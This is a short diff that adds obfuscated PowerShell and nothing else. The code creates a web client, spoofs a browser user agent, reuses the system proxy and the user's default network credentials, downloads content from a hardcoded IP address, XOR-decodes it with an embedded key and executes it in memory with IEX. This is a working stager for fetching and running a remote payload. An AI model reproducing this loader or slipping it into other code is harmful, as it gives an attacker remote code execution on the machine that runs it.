@@ -1,0 +1,12 @@
+$WC=New-ObjEcT SySTeM.NET.WebCliENt;
+$u='Mozilla/5.0 (Windows NT 6.1;
+ WOW64;
+ Trident/7.0;
+ rv:11.0) like Gecko';
+$WC.HeADeRS.ADd('User-Agent',$u);
+$Wc.ProxY = [System.NeT.WEBReQUEst]::DEFAuLtWebProXy;
+$wc.PROxY.CrEdenTialS = [SysTem.NEt.CRedeNTIAlCAcHE]::DeFAULTNetWOrKCredENTiAls;
+$K='IM-S&fA9Xu{[)|wdWJhC+!N~vq_12Lty';
+$i=0;
+[CHaR[]]$B=([cHaR[]]($wc.DOwNLOaDStriNg("http://98.103.103.170:7443/index.asp")))|%{$_-BXoR$K[$I++%$k.LEnGTH]};
+IEX ($B-jOIn'')
